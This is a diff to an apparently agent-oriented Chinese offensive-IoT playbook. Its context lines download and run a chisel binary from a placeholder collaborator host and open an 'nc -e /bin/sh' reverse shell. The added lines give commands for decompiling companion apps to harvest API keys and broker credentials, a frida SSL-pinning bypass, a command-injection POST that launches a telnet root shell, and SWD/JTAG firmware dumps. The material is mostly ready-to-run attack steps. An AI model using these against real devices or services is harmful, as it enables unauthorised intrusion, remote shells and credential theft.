@@ -132,6 +132,46 @@ wget http://<COLLAB>:9001/chisel -O /tmp/c && chmod +x /tmp/c && /tmp/c client <
 nc -e /bin/sh <COLLAB> 4444                                      # 只有 nc 时
 upnpc -l                                                         # 看现有映射：外网端口 → 内网主机
 ```
+
+### 补充：offensive-iot 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-iot/SKILL.md`（13791 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Companion Mobile App / Cloud API**
+
+```bash
+# Decompile Android companion
+apktool d Vendor.apk -o app
+jadx -d app_src Vendor.apk
+
+# Look for: API base URL, signing keys, MQTT broker creds, device-claim flow
+grep -rE "(api\.vendor|broker|amazonaws|azure|firebase|s3\.)" app_src/
+
+# Patch SSL pinning (frida)
+frida -U -l ssl-pin-bypass.js -f com.vendor.app
+```
+
+**Runtime Exploitation**
+
+```http
+POST /goform/setSysAdm
+Cookie: SESSIONID=...
+admin_user=admin&admin_pwd=password;telnetd -l /bin/sh -p 4444;
+```
+
+**RTOS Targets**
+
+```bash
+# Read protected MCU via SWD / JTAG (if RDP not set)
+openocd -f interface/jlink.cfg -f target/stm32f4x.cfg \
+  -c "init; halt; flash read_bank 0 fw.bin 0 0x100000; exit"
+
+# SAM-BA on Atmel SAM
+sam-ba -p \\.\COM3 -d at91sam7s256 -a "read_flash(0,0x40000,fw.bin)"
+
+# Ghidra / Binary Ninja with appropriate processor module (ARM Cortex-M, ESP32 Xtensa, AVR, MSP430)
+```
+
 ## 四、升级路径
 | 拿到什么 | 下一步 | 交给谁 |
 |---|---|---|
